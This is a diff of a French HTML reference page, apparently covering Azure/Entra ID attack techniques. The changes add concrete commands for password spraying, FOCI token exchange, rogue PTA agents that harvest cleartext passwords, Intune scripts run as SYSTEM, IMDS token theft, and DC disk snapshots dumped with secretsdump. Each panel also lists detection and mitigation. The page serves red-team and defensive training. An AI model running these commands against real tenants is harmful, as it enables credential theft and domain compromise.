+      <div class="ad-point">Extraction : <code>Get-MgUserMessage -UserId cible@<span class="ad-a"></span>domaine.lab -Top 50</code> avec <code>Connect-MgGraph -TenantId &lt;tenant&gt; -ClientSecretCredential (Get-Credential -Credential &lt;appId&gt;)</code> (permission applicative <code>Mail.Read</code>), ou <code>ROADtools</code> pour l&rsquo;exploration large.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-mfa-fatigue" aria-label="Fatigue MFA" data-panneau="mfa-fatigue">
       <h2>Fatigue MFA</h2>
@@ -2730,8 +2783,9 @@
       <div class="ad-point">Connexions réussies à des heures inhabituelles, suivies d&rsquo;un enrôlement MFA supplémentaire.</div>
       <div class="ad-point"><strong>Parade</strong> : number matching (le numéro à saisir casse le réflexe « approuver tout »), MFA résistante au phishing, verrouillage après N échecs.</div>
       <h3>Outils</h3>
-      <div class="ad-point">Déclenchement par simple connexion répétée (OWA, Teams) — le push part à chaque tentative.</div>
-      <div class="ad-point">Scripts publics de « MFA push bombing » automatisent la rafale.</div>
+      <div class="ad-point">Chaque authentification interactive avec un mot de passe valide déclenche un push (portail de connexion, Outlook, Teams) : les scripts de « push bombing » rejouent la requête de connexion en boucle — jamais le flux ROPC, qui ne déclenche pas de push.</div>
+      <div class="ad-point">Préparatifs : <code>Invoke-MSOLSpray</code> valide le mot de passe, <code>Invoke-MFASweep -Identity utilisateur@<span class="ad-a"></span>domaine.lab</code> montre où l&rsquo;MFA s&rsquo;applique ; le nombre de pushes et les délais sont bornés par les limitations de Microsoft Authenticator (paramètre « App enforce limitations »).</div>
+      <div class="ad-point">Après acceptation, l&rsquo;attaquant tient la session de son navigateur (cookie <code>ESTSAUTHPERSISTENT</code>) : <code>roadtx browserprtinject -u utilisateur@<span class="ad-a"></span>domaine.lab -r msgraph -c msteams</code> en tire un PRT (fiche Vol de PRT).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-foci" aria-label="Jetons FOCI (apps first-party)" data-panneau="foci">
       <h2>Jetons FOCI (apps first-party)</h2>
@@ -2753,8 +2807,9 @@
       <div class="ad-point">Connexions Azure CLI sans usage légitime côté utilisateur.</div>
       <div class="ad-point"><strong>Parade</strong> : token protection (liaison du jeton au poste), accès conditionnel strict sur les apps CLI, révoquer les refresh tokens après incident.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>ROADtools</code> et scripts d&rsquo;échange FOCI (famille OAuth de Microsoft).</div>
-      <div class="ad-point">Détection : journaux de connexion avec <code>incomingTokenType</code> et app IDs incohérents.</div>
+      <div class="ad-point"><code>roadtx refreshtokento -c msteams -r msgraph</code> — échange le refresh token de <code>.roadtools_auth</code> vers une autre ressource en gardant le client FOCI d&rsquo;origine ; <code>roadtx gettokens --refresh-token &lt;RT&gt; -c msteams -r msgraph</code> fait le même échange avec un RT donné.</div>
+      <div class="ad-point">TokenTactics (rvrsh3ll) : <code>Import-Module .\TokenTactics.psd1 ; Invoke-RefreshToMSGraphToken -domain domaine.lab -ClientId 1b730954-1685-4b74-9bfd-dac224a7b894 -refreshToken &lt;RT&gt;</code>, <code>Invoke-RefreshToOutlookToken -domain domaine.lab -refreshToken &lt;RT&gt;</code> — même mécanique, client par client.</div>
+      <div class="ad-point"><code>roadtx getscope --foci</code> liste les clients FOCI connus ; détection : journaux de connexion avec <code>incomingTokenType</code> et app IDs incohérents.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-pta-fantome" aria-label="Agent PTA fantôme" data-panneau="pta-fantome">
       <h2>Agent PTA fantôme</h2>
@@ -2776,8 +2831,9 @@
       <div class="ad-point">Journaux d&rsquo;enregistrement d&rsquo;agent (<code>onPremisesPublishingProfiles</code>) hors fenêtre de change.</div>
       <div class="ad-point"><strong>Parade</strong> : PIM sur les rôles sensibles, alertes sur l&rsquo;enregistrement d&rsquo;agent, revoir les agents après tout incident d&rsquo;admin.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>AADInternals</code> : <code>Get-AADIntAccessTokenForPTA</code> puis installation d&rsquo;un agent pirate.</div>
-      <div class="ad-point">Audit : portail Entra → « Authentification pass-through » → agents.</div>
+      <div class="ad-point">AADInternals : <code>Get-AADIntAccessTokenForPTA -SaveToCache</code> (admin global), puis <code>Register-AADIntPTAAgent -MachineName 'serveur.domaine.lab'</code> — l&rsquo;agent fantôme approuvé valide ensuite n&rsquo;importe quel mot de passe pour n&rsquo;importe quel utilisateur.</div>
+      <div class="ad-point">PTASpy, sur un vrai serveur d&rsquo;agent (en SYSTEM) : <code>Export-AADIntProxyAgentCertificates</code>, <code>Export-AADIntProxyAgentBootstraps</code>, <code>Install-AADIntPTASpy</code>, puis <code>Get-AADIntPTASpyLog</code> — les mots de passe en clair qui transitent.</div>
+      <div class="ad-point">Audit : portail Entra → « Authentification directe » → agents, ou <code>Get-AADIntProxyAgents</code> (AADInternals) ; alerte sur tout serveur d&rsquo;agent inconnu.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-sp-secrets" aria-label="Secrets de principal de service" data-panneau="sp-secrets">
       <h2>Secrets de principal de service</h2>
@@ -2799,8 +2855,9 @@
       <div class="ad-point">Connexions de principal de service inhabituelles (nouvelle IP, nouveau secret, volume anormal).</div>
       <div class="ad-point"><strong>Parade</strong> : ne pas utiliser le rôle d&rsquo;admin d&rsquo;app pour les SP d&rsquo;éditeurs, managed identities quand c&rsquo;est possible, alertes sur les nouveaux secrets.</div>
       <h3>Outils</h3>
-      <div class="ad-point">Portail Entra → Applications d&rsquo;entreprise → Secrets ; ou Graph API.</div>
-      <div class="ad-point"><code>ROADtools</code> / <code>AADInternals</code> pour les jetons <code>client_credentials</code> après l&rsquo;ajout du secret.</div>
+      <div class="ad-point">Ajouter un secret : <code>Add-MgApplicationPassword -ApplicationId &lt;id_objet&gt; -PasswordCredential @{displayName='maintenance'; endDateTime=(Get-Date).AddMonths(6)}</code> — le secret sort dans <code>.SecretText</code> ; Azure CLI <code>az ad app credential reset --id &lt;appId&gt;</code>.</div>
+      <div class="ad-point">S&rsquo;authentifier : <code>az login --service-principal --username &lt;appId&gt; --password &lt;secret&gt; --tenant &lt;tenant&gt;</code> ; <code>Connect-MgGraph -TenantId &lt;tenant&gt; -ClientSecretCredential (Get-Credential -Credential &lt;appId&gt;)</code> (le mot de passe du PSCredential est le secret) ; <code>roadtx appauth -c &lt;appId&gt; -p &lt;secret&gt; -t &lt;tenant&gt; -r https://graph.microsoft.com</code>.</div>
+      <div class="ad-point">Énumération : <code>Get-MgServicePrincipal -Filter &quot;appId eq '&lt;appId&gt;'&quot; -All</code>, <code>Get-MgApplication -All -Property PasswordCredentials,KeyCredentials</code> ; révoquer avec <code>Remove-MgApplicationPassword -ApplicationId &lt;id&gt; -KeyId &lt;keyId&gt;</code>.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-intune-scripts" aria-label="Intune : scripts en SYSTEM" data-panneau="intune-scripts">
       <h2>Intune : scripts en SYSTEM</h2>
@@ -2822,8 +2879,9 @@
       <div class="ad-point">Sur les postes : scripts Intune inconnus dans les journaux d&rsquo;exécution (IntuneManagementExtension.log).</div>
       <div class="ad-point"><strong>Parade</strong> : rôles Intune restreints (pas de Global Admin), affectations revues, EDR sur les postes des admins.</div>
       <h3>Outils</h3>
-      <div class="ad-point">Portail Intune → Appareils → Scripts ; ou Graph API.</div>
-      <div class="ad-point">Chaîne classique : SYSTEM sur poste → dump de LSASS (voir fiche « Dump de LSASS »).</div>
+      <div class="ad-point">Graph (bêta, droit <code>DeviceManagementScripts.ReadWrite.All</code>) : <code>Invoke-MgGraphRequest -Method POST -Uri 'https://graph.microsoft.com/beta/deviceManagement/deviceManagementScripts' -Body @{displayName='maintenance'; fileName='maintenance.ps1'; scriptContent=&lt;base64&gt;; runAsAccount='system'; roleScopeTagIds=@('0'); enforceSignatureCheck=$false}</code> — pas de cmdlet stable dans le SDK PowerShell, d&rsquo;où l&rsquo;appel direct.</div>
+      <div class="ad-point">Affecter le script à un groupe (portail Intune → Appareils → Scripts, ou <code>POST …/deviceManagementScripts/&lt;id&gt;/assign</code>), puis lire les résultats (<code>GET …/deviceRunDetails</code>).</div>
+      <div class="ad-point">Le script tourne en SYSTEM sur chaque appareil ciblé : chaîne classique SYSTEM → dump LSASS (fiche dédiée) → mouvement latéral.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-app-proxy" aria-label="Application Proxy" data-panneau="app-proxy">
       <h2>Application Proxy</h2>
@@ -2845,8 +2903,8 @@
       <div class="ad-point">Installations de connecteur hors fenêtre de change (audit Entra + journaux des serveurs).</div>
       <div class="ad-point"><strong>Parade</strong> : rôles restreints, connecteurs jamais sur un DC, pré-authentification Entra obligatoire.</div>
       <h3>Outils</h3>
-      <div class="ad-point">Portail Entra → Application Proxy → publier une app ; connecteur à télécharger.</div>
-      <div class="ad-point">Énumération : <code>Get-MgApplication</code> ou journaux d&rsquo;audit « Publish application ».</div>
+      <div class="ad-point">Publier une application interne : portail Entra → Application Proxy (un connecteur à installer sur un hôte interne avec ligne de mire vers l&rsquo;application), puis l&rsquo;application et son URL externe.</div>
+      <div class="ad-point">Énumération : <code>Get-MgApplication -All -Property OnPremisesPublishing</code> (URLs externes, connecteurs) ; <code>Get-AADIntProxyAgents</code> (AADInternals) liste les connecteurs ; journaux d&rsquo;audit « Publish application » et « Add connector ».</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-auth-heritage" aria-label="Authentification héritée" data-panneau="auth-heritage">
       <h2>Authentification héritée</h2>
@@ -2868,8 +2926,9 @@
       <div class="ad-point">Tentatives réussies sur protocole hérité pour des comptes « MFA everywhere ».</div>
       <div class="ad-point"><strong>Parade</strong> : accès conditionnel « Bloquer l&rsquo;authentification héritée », désactivation de l&rsquo;auth basique Exchange Online (imposée par Microsoft), MFA partout.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>MSOLSpray</code> (Office 365) — spray via l&rsquo;endpoint Entra, détectable mais réel.</div>
-      <div class="ad-point">Pour IMAP : <code>curl --url 'imaps://outlook.office365.com/'</code> avec AUTH PLAIN.</div>
+      <div class="ad-point"><code>Import-Module MSOLSpray.ps1 ; Invoke-MSOLSpray -UserList utilisateurs.txt -Password 'MotDePasse1!'</code> — spray sur le point de terminaison Entra ; <code>-OutFile</code> pour les succès.</div>
+      <div class="ad-point"><code>Invoke-MFASweep -Identity utilisateur@<span class="ad-a"></span>domaine.lab</code> (dafthack) teste quelles méthodes MFA s&rsquo;appliquent à quels protocoles (EWS, ROPC, Graph, IMAP…) ; <code>roadtx gettokens -u utilisateur@<span class="ad-a"></span>domaine.lab -p motdepasse -r msgraph</code> tente ROPC, qui ignore l&rsquo;MFA.</div>
+      <div class="ad-point">L&rsquo;authentification de base IMAP/POP est désactivée dans tous les tenants depuis 2023 : le reste de l&rsquo;héritage se joue sur SOAP EWS, MAPI et les flux OAuth sans MFA.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-groupes-dynamiques" aria-label="Groupes dynamiques" data-panneau="groupes-dynamiques">
       <h2>Groupes dynamiques</h2>
@@ -2891,8 +2950,8 @@
       <div class="ad-point">Revue des règles dynamiques : quels attributs, écrits par qui ?</div>
       <div class="ad-point"><strong>Parade</strong> : règles sur des attributs admin-only (extensionAttribute on-prem), PIM sur les rôles, revue des groupes dynamiques.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>Get-MgGroup -Filter &quot;membershipRuleProcessingState eq 'On'&quot;</code> — les groupes dynamiques.</div>
-      <div class="ad-point">Modification : Graph Explorer ou <code>Update-MgUser</code> sur l&rsquo;attribut ciblé.</div>
+      <div class="ad-point"><code>Get-MgGroup -Filter &quot;membershipRuleProcessingState eq 'On'&quot; -All -Property MembershipRule</code> — la règle dit quel attribut place un utilisateur dans le groupe.</div>
+      <div class="ad-point">Modification : <code>Update-MgUser -UserId utilisateur -Department 'Direction'</code> sur l&rsquo;attribut ciblé ; l&rsquo;appartenance se recalcule seule (quelques minutes).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-dns-abandonne" aria-label="Domaine DNS abandonné" data-panneau="dns-abandonne">
       <h2>Domaine DNS abandonné</h2>
@@ -2915,7 +2974,7 @@
       <div class="ad-point"><strong>Parade</strong> : inventaire des noms externes, suppression des entrées DNS orphelines, verrouillage du tenant (domaines réservés).</div>
       <h3>Outils</h3>
       <div class="ad-point"><code>can-i-take-over-xyz</code> (référence des services vulnérables), <code>subjack</code>, <code>nuclei -t takeover</code>.</div>
-      <div class="ad-point">Entra : <code>Get-MgDomain</code> sur le domaine suspect.</div>
+      <div class="ad-point">Entra : <code>Get-MgDomain</code> liste les domaines vérifiés ; <code>New-MgDomain -DomainId 'sous-domaine.lab'</code> tente d&rsquo;ajouter un domaine non vérifié dans <strong>notre</strong> tenant, puis <code>Get-MgDomainVerificationDnsRecord -DomainId 'sous-domaine.lab'</code> donne la preuve TXT/MX à produire.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-imds-identity" aria-label="Identités managées (IMDS)" data-panneau="imds-identity">
       <h2>Identités managées (IMDS)</h2>
@@ -2937,8 +2996,9 @@
       <div class="ad-point">Accès Key Vault anormaux depuis des VM qui n&rsquo;en ont pas l&rsquo;usage.</div>
       <div class="ad-point"><strong>Parade</strong> : rôles de l&rsquo;identité au strict minimum, filtrer l&rsquo;IMDS (pas d&rsquo;accès réseau à 169.254.169.254 pour les process non approuvés), logs d&rsquo;accès Key Vault.</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>curl -H 'Metadata: true' 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&amp;resource=https://vault.azure.net'</code>.</div>
-      <div class="ad-point"><code>ROADtools</code>, <code>AzureCli</code> pour consommer les jetons obtenus.</div>
+      <div class="ad-point">VM Azure : <code>curl -s -H Metadata:true 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&amp;resource=https%3A%2F%2Fmanagement.azure.com%2F'</code> — <code>client_id=&lt;id&gt;</code> pour une identité affectée à l&rsquo;utilisateur ; un SSRF suffit si l&rsquo;en-tête <code>Metadata</code> passe.</div>
+      <div class="ad-point">App Service / Functions : <code>Invoke-RestMethod -Headers @{'X-IDENTITY-HEADER'=$env:IDENTITY_HEADER} -Uri &quot;$env:IDENTITY_ENDPOINT?resource=https://vault.azure.net&amp;api-version=2019-08-01&quot;</code> ; Azure Arc : relever le défi <code>WWW-Authenticate Basic realm=&lt;fichier&gt;</code> (lecture en root) puis <code>curl -H Metadata:true -H &quot;Authorization: Basic $(cat &lt;fichier&gt;)&quot; 'http://127.0.0.1:40342/metadata/identity/oauth2/token?api-version=2019-11-01&amp;resource=…'</code>.</div>
+      <div class="ad-point">Utiliser le jeton : <code>curl -H 'Authorization: Bearer &lt;jeton&gt;' 'https://management.azure.com/subscriptions?api-version=2020-01-01'</code> ou contre Graph selon la <code>resource</code> demandée.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-hybrid-runbook" aria-label="Runbook hybride" data-panneau="hybrid-runbook">
       <h2>Runbook hybride</h2>
@@ -2960,8 +3020,9 @@
       <div class="ad-point">Sur le worker : exécutions de runbooks inattendues, processus PowerShell parentAutomationAgent.</div>
       <div class="ad-point"><strong>Parade</strong> : rôles Automation restreints, workers épinglés et surveillés (EDR), runbooks sous revue de code.</div>
       <h3>Outils</h3>
-      <div class="ad-point">Portail Azure → Automation → Runbooks ; ou <code>Az</code> PowerShell (<code>Start-AzAutomationRunbook</code>).</div>
-      <div class="ad-point">Chaîne vers l&rsquo;AD : <code>secretsdump</code> local, mouvement latéral (voir fiches dédiées).</div>
+      <div class="ad-point">Portail Azure → Automation → Runbooks, ou <code>New-AzAutomationRunbook -Name 'x' -Type PowerShell -AutomationAccountName &lt;compte&gt; -ResourceGroupName &lt;rg&gt;</code>, <code>Import-AzAutomationRunbook -Path .\x.ps1 -Name x -Type PowerShell -Published -AutomationAccountName &lt;compte&gt; -ResourceGroupName &lt;rg&gt;</code>, <code>Publish-AzAutomationRunbook -Name x -AutomationAccountName &lt;compte&gt; -ResourceGroupName &lt;rg&gt;</code>.</div>
+      <div class="ad-point">Exécuter sur un Worker hybride : <code>Start-AzAutomationRunbook -Name x -AutomationAccountName &lt;compte&gt; -ResourceGroupName &lt;rg&gt; -RunOn &lt;groupe_de_workers_hybrides&gt; -Wait</code> — le script tourne sur le serveur on-prem, souvent en SYSTEM.</div>
+      <div class="ad-point">Chaîne vers l&rsquo;AD : le worker est un serveur du domaine ; dump local puis mouvement latéral (<code>impacket-secretsdump -use-vss domaine.lab/administrateur:motdepasse@<span class="ad-a"></span>10.0.0.30</code>, fiches dédiées).</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-dc-dans-azure" aria-label="DC dans Azure" data-panneau="dc-dans-azure">
       <h2>DC dans Azure</h2>
@@ -2983,8 +3044,9 @@
       <div class="ad-point">Alertes sur les exports de disques vers des URL signées.</div>
       <div class="ad-point"><strong>Parade</strong> : rôles Azure au strict minimum (PIM), DC hors des abonnements partagés, chiffrement de disque avec clés gérées (CMK).</div>
       <h3>Outils</h3>
-      <div class="ad-point"><code>az snapshot create</code> puis <code>az disk grant-access -s 3600</code> pour l&rsquo;URL signée.</div>
-      <div class="ad-point"><code>guestmount</code> / <code>7z</code> sur le VHD, puis <code>secretsdump.py</code> avec SYSTEM + ntds.dit.</div>
+      <div class="ad-point"><code>az snapshot create -g &lt;rg&gt; -n copie --source &lt;id_du_disque_du_DC&gt;</code> (un DC éteint d&rsquo;abord : <code>az vm deallocate -g &lt;rg&gt; -n &lt;vm&gt;</code> ; à chaud, le VSS du disque suffit), puis <code>az snapshot grant-access --duration-in-seconds 3600 --name copie --resource-group &lt;rg&gt;</code> — URL SAS signée.</div>
+      <div class="ad-point"><code>azcopy cp '&lt;URL SAS&gt;' dc.vhd</code> puis <code>guestmount -a dc.vhd -i /mnt/dc --ro</code> (ou <code>7z x dc.vhd</code>) : récupérer <code>Windows/NTDS/ntds.dit</code> et <code>Windows/System32/config/SYSTEM</code>.</div>
+      <div class="ad-point"><code>impacket-secretsdump -system SYSTEM -ntds ntds.dit LOCAL</code> — tous les hash du domaine, <code>krbtgt</code> compris, sans un seul échange DRSUAPI vu du DC.</div>
     </article>
   </div>
 
